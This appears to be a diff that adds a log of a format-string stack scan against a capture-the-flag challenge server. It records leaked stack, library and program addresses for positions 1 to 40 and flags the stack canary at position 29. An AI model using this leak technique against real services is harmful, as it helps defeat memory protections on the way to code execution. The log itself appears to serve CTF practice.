@@ -1,0 +1,93 @@
+Remote format-string stack scan against chal.tuctf.com:30008
+
+--- positions 1..20 ---
+Tulsa City Yard, salt shed. Night shift order book.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 0 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 1 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 2 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 3 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> ---- salt orders ----
+  0. 0x7ffdf4a0a760.0x55f5f2821040.(nil).(nil).0x64  (no note)
+  1. (nil).0x14ce5c600.0x7ffdf4a0c8a0.0x55f5f281e7eb.0x1  (no note)
+  2. 0x7f7464fd924a.(nil).0x55f5f281e76b.0x100000000.0x7ffdf4a0c9b8  (no note)
+  3. 0x7ffdf4a0c9b8.0xf68fafaec40f701b.(nil).0x7ffdf4a0c9c8.0x55f5f2820d78  (no note)
+
+1) new order  2) board  3) note  4) leave
+> 
+
+--- positions 21..40 ---
+Tulsa City Yard, salt shed. Night shift order book.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 0 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 1 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 2 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> Truck name: Order 3 is on the board.
+
+1) new order  2) board  3) note  4) leave
+> ---- salt orders ----
+  0. 0x7f3082622020.0x7913b452907e50c3.0x788ab620f61a50c3.(nil).(nil)  (no note)
+  1. (nil).0x7ffc037b9238.0x7ffc037b9238.0x5d1913fcc768ee00.0xd  (no note)
+  2. 0x7f308242a305.0x55ae27c4176b.0x55ae27c43d78.(nil).(nil)  (no note)
+  3. (nil).0x55ae27c410e0.0x7ffc037b9230.(nil).(nil)  (no note)
+
+1) new order  2) board  3) note  4) leave
+> 
+
+=== SUMMARY ===
+1 0x7ffdf4a0a760
+2 0x55f5f2821040
+3 (nil)
+4 (nil)
+5 0x64
+6 (nil)
+7 0x14ce5c600
+8 0x7ffdf4a0c8a0
+9 0x55f5f281e7eb
+10 0x1
+11 0x7f7464fd924a
+12 (nil)
+13 0x55f5f281e76b
+14 0x100000000
+15 0x7ffdf4a0c9b8
+16 0x7ffdf4a0c9b8
+17 0xf68fafaec40f701b
+18 (nil)
+19 0x7ffdf4a0c9c8
+20 0x55f5f2820d78
+21 0x7f3082622020
+22 0x7913b452907e50c3
+23 0x788ab620f61a50c3
+24 (nil)
+25 (nil)
+26 (nil)
+27 0x7ffc037b9238
+28 0x7ffc037b9238
+29 0x5d1913fcc768ee00   <-- stack canary (low byte 0x00)
+30 0xd
+31 0x7f308242a305
+32 0x55ae27c4176b
+33 0x55ae27c43d78
+34 (nil)
+35 (nil)
+36 (nil)
+37 0x55ae27c410e0
+38 0x7ffc037b9230
+39 (nil)
+40 (nil)
